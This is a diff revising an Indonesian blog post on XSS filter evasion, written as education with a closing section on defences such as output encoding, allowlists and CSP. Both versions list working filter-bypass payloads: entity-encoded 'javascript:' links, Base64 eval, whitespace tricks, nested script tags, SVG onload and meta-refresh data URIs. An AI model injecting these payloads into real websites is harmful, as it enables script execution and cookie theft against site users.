@@ -1,63 +1,66 @@
 ---
 title: XSS Filter Evasion | Tegal1337
 date: '2019-11-13T17:43:00+07:00'
-lastmod: '2019-11-13T17:43:00+07:00'
+lastmod: '2026-12-14T03:00:00+07:00'
 url: /xss-filter-evasion-tegal1337/
-author: Danang Avan M
+author: Danang Avan Maulana
 categories:
 - Security Tips
 - XSS
 tags: []
-description: (XSS Filter Evasion) mengacu pada berbagai metode yang digunakan oleh attacker untuk mem-bypass filter XSS (Cross-Site Scripting). Ada…
+description: Teknik XSS filter evasion untuk melewati filter Cross-Site Scripting, seperti encoding karakter, whitespace, manipulasi tag, dan vektor lama, serta cara melindungi web dengan benar.
 wp_id: 2672
 authors:
 - dalpan
 ---
 
-(XSS Filter Evasion) mengacu pada berbagai metode yang digunakan oleh attacker untuk mem-bypass filter [XSS (Cross-Site Scripting)](/mengenal-xss-cross-site-scripting-tegal1337/). Ada banyak cara untuk menginjeksi JavaScript code ke dalam halaman web yang dijalankan oleh klien, dan dengan browser, si attacker juga tidak hanya harus mengeksploitasi kerentanan aplikasi, tapi juga harus menghindari input validation yang dilakukan oleh aplikasi dan server. Pada kesempatan kali ini saya akan membahas bagaimana menghindari penyerangan dan beberapa bypass filter XSS agar nantinya web kita bisa lebih aman.   
-[![](xss-2c871c.jpg)](xss-2c871c.jpg) **Apa itu XSS Filter dan Kapan Digunakan?**
+**XSS filter evasion** adalah berbagai metode yang dipakai penyerang untuk melewati filter [XSS (Cross-Site Scripting)](/mengenal-xss-cross-site-scripting-tegal1337/). Ada banyak cara menyisipkan kode JavaScript ke halaman web yang dijalankan di browser pengguna. Penyerang tidak hanya harus menemukan kerentanan di aplikasi, tetapi juga harus lolos dari validasi input yang dilakukan aplikasi dan server. Di artikel ini saya membahas beberapa teknik bypass filter XSS dan cara melindungi web dari serangan ini, supaya web kita bisa lebih aman.
 
-Sebelum kita membahas lebih jauh mengenai bagaimana menghindari penyerangan dan beberapa bypass filter XSS, mari kita lihat konsep filter XSS. Pada tingkat aplikasi, input validation dilakukan untuk mendeteksi dan mencegah injeksi code. Pemfilteran dapat dilakukan secara lokal di browser atau selama pemrosesan di sisi server.
+[![](xss-2c871c.jpg)](xss-2c871c.jpg)
 
-Umumnya filter input validation code akan mem-filter payload XSS, seperti tag &lt;script&gt;. Pemfilteran reguler expressions (regex) dan code string blacklist. Jika code yang berpotensi berbahaya ditemukan, filter dapat memblokir seluruh halaman atau hanya fragmen code yang mencurigakan.
+**Apa itu XSS filter dan kapan digunakan?**
 
-XSS Filter yang dilakukan browser juga hanya mencakup Reflected XSS, di mana code yang di injeksi oleh si attacker langsung ter-reflect di browser klien. Filter dan auditor tidak diperuntukan untuk menangani upaya serangan XSS di mana kode serangan tidak deksekusi oleh browser, seperti DOM-Based XSS dan Stored XSS.
+Sebelum membahas teknik bypass, mari pahami dulu konsep filter XSS. Di tingkat aplikasi, validasi input dilakukan untuk mendeteksi dan mencegah injeksi kode. Penyaringan bisa dilakukan di browser atau saat pemrosesan di sisi server.
 
-**Bagaimana Attacker bisa mem-bypass XSS Filter ?**
+Umumnya filter mencari pola payload XSS, misalnya tag `<script>`, dengan *regular expression* (regex) atau daftar hitam (*blacklist*) string tertentu. Jika kode yang berpotensi berbahaya ditemukan, filter bisa memblokir seluruh request atau hanya membuang bagian yang mencurigakan.
 
-XSS Filtering sendiri sudah cukup membuat si attacker kesulitan untuk melakukan serangan, dimana code skrip yang berhasil di inject juga harus melewati filter. Sementara serangan XSS umumnya menargetkan kerentanan aplikasi dan missconfigurations.
+Filter XSS bawaan browser (seperti XSS Auditor di Chrome dan XSS filter di Internet Explorer) dulu hanya menangani *reflected XSS*, yaitu ketika kode yang disuntikkan langsung dipantulkan di respons. Filter ini tidak dirancang untuk menangani *stored XSS* maupun *DOM-based XSS*. Kini filter bawaan tersebut sudah dihapus dari browser modern, karena sering bisa dilewati dan justru bisa disalahgunakan. Perlindungan sepenuhnya menjadi tanggung jawab aplikasi.
 
-**Contoh teknik Bypass Filter XSS**
+**Bagaimana penyerang melewati filter XSS?**
+
+Filter memang mempersulit serangan, karena payload yang disuntikkan harus lolos dari pengecekan. Tapi filter berbasis daftar hitam hanya mengenali pola yang sudah diketahui. Penyerang tinggal mencari cara lain menulis kode yang sama, yang tetap dipahami browser tapi tidak dikenali filter.
+
+**Contoh teknik bypass filter XSS**
 
 **Character Encoding Tricks**
 
-Untuk mem-bypass filter yang mengandalkan teks scanning untuk string yang mencurigakan, si attacker bisa me-encode sejumlah karakter dalam berbagai cara:
+Untuk melewati filter yang mencari string mencurigakan, penyerang bisa menulis karakter dalam berbagai bentuk *encoding*.
 
-Beberapa atau semua karakter dapat ditulis sebagai HTML entities dengan kode ASCII untuk mem-bypass filter yang langsung mencari string seperti javascript:
+Sebagian atau semua karakter ditulis sebagai *HTML entity* desimal, untuk melewati filter yang mencari string seperti `javascript:`:
 
 ```
 <a href="&#106;avascript:alert('Successful XSS')">Click this link!</a>
 ```
 
-Menggunakan Hexadecimal encoding untuk mem-bypass filter HTML entities
+Memakai *HTML entity* heksadesimal, untuk melewati filter yang hanya mengenali entity desimal:
 
 ```
 <a href="&#x6A;avascript:alert(document.cookie)">Click this link!</a>
 ```
 
-Obfuscate menggunakan Base64 encoding
+Menyamarkan payload dengan Base64:
 
 ```
 <body onload="eval(atob('YWxlcnQoJ1N1Y2Nlc3NmdWwgWFNTJyk='))">
 ```
 
-Semua karakter yang di encoding
+Entity dengan angka nol di depan dan tanpa titik koma, yang tetap dipahami browser:
 
 ```
 <a href="&#x6A;avascript&#0000058&#0000097lert('Successful XSS')">Click this link!</a>
 ```
 
-Meng-hide XSS Payload
+Memakai event handler dan `String.fromCharCode` agar tidak ada string mencurigakan yang terbaca langsung:
 
 ```
 <iframe src=# onmouseover=alert(String.fromCharCode(88,83,83))></iframe>
@@ -65,19 +68,19 @@ Meng-hide XSS Payload
 
 **Whitespace Embedding**
 
-Karakter tab diabaikan ketika mem-parsing kode, (not support for modern browser):
+Karakter tab di dalam skema URL dulu diabaikan oleh sebagian browser lama (tidak berlaku di browser modern):
 
 ```
 <img src="java    script:al ert('Successful XSS')">
 ```
 
-Tab saat di encode
+Tab yang ditulis sebagai entity:
 
 ```
 <img src="java&#x09;script:al&#x09;ert('Successful XSS')">
 ```
 
-Sama seperti tab, newline (garis baru) biasanya di abaikan
+Sama seperti tab, karakter baris baru di dalam skema URL juga diabaikan oleh parser URL:
 
 ```
 <a href="jav&#x0A;a
@@ -87,19 +90,19 @@ XSS')">Visit google.com</a>
 
 **Tag manipulation**
 
-Jika filter hanya meng-scan kode satu kali dan menghapus tag tertentu, seperti &lt;script&gt;, kita bisa manipulasi dengan menuliskan ulang kodenya
+Jika filter hanya memindai sekali lalu menghapus tag tertentu seperti `<script>`, tag bisa disusun sedemikian rupa sehingga hasil penghapusannya justru membentuk tag yang utuh:
 
 ```
 <scr<script>ipt>document.write("Successful XSS")</scr<script>ipt>
 ```
 
-Menggunakan slash tanpa whitespace diseluruh string
+Memakai garis miring sebagai pengganti spasi, untuk melewati filter yang mencari pola dengan spasi:
 
 ```
 <img/src="funny.jpg"onload=&#x6A;avascript:eval(alert('Successful&#32XSS'))>
 ```
 
-contoh lain tanpa whitespace ([menggunakan tag svg](/bug-bounty-xss-file-upload-vulnerability/))
+Contoh lain tanpa spasi ([memakai tag SVG](/bug-bounty-xss-file-upload-vulnerability/)):
 
 ```
 <svg/onload=alert('XSS')>
@@ -107,36 +110,41 @@ contoh lain tanpa whitespace ([menggunakan tag svg](/bug-bounty-xss-file-upload-
 
 **Legacy Methods**
 
-Terkahir, berikut adalah beberapa vektor yang ditolak oleh sebagian besar browser modern:
+Terakhir, berikut beberapa vektor lama yang sudah ditolak oleh sebagian besar browser modern, tapi masih berguna untuk memahami pola dan menguji aplikasi lama:
 
-Background image manipulation
+Manipulasi *background image*:
 
 ```
 <body background="javascript:alert('Successful XSS')">
 ```
 
-atau bisa menggunakan style
+Atau lewat atribut `style`:
 
 ```
 <div style="background-image:url(javascript:alert('Successful XSS'))">
 ```
 
-Image tanpa tag &lt;img&gt;
+Gambar tanpa tag `<img>`:
 
 ```
 <input type="image" src="javascript:alert('Successful XSS')">
 ```
 
-Redirect menggunakan meta tag
+Redirect memakai tag meta:
 
 ```
-<meta http-equiv="refresh" content="0;url=data:text/html base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K">
+<meta http-equiv="refresh" content="0;url=data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K">
 ```
 
-**Bagaimana cara mem-protect web dari serangan Cross-Site Scripting ini**
+**Bagaimana melindungi web dari XSS?**
 
-Walaupun dengan cara memfilter ratusan cara jelas bukanlah solusi. Filter tidak mencegah serangan XSS hanya meminimalisir suksesnya serangan.
+Contoh-contoh di atas menunjukkan bahwa menyaring ratusan variasi payload jelas bukan solusi. Filter tidak mencegah XSS, hanya mempersulitnya.
 
-Dengan menulis secure code yang selalu up to date masalah serangan XSS ini atau bisa menggunakan HTTP Security Header yang sesuai terutama Content Security Policy (CSP) yang dikonfigurasi dengan benar, dan juga kalian bisa mengetest web kalian sendiri menggunakan tool vulnerability scanner.
+Perlindungan yang benar:
+
+- **Encode output sesuai konteks** (HTML, atribut, JavaScript, URL) setiap kali menampilkan data dari pengguna. Template engine modern dengan *auto-escaping* sangat membantu.
+- **Validasi input dengan daftar yang diizinkan** (*allowlist*), misalnya hanya mengizinkan skema `http:` dan `https:` untuk URL.
+- **Pasang Content Security Policy (CSP)** yang dikonfigurasi dengan benar sebagai lapisan pertahanan tambahan.
+- **Uji aplikasi sendiri** secara rutin, baik manual maupun dengan *vulnerability scanner*.
 
 (Tegal1337)
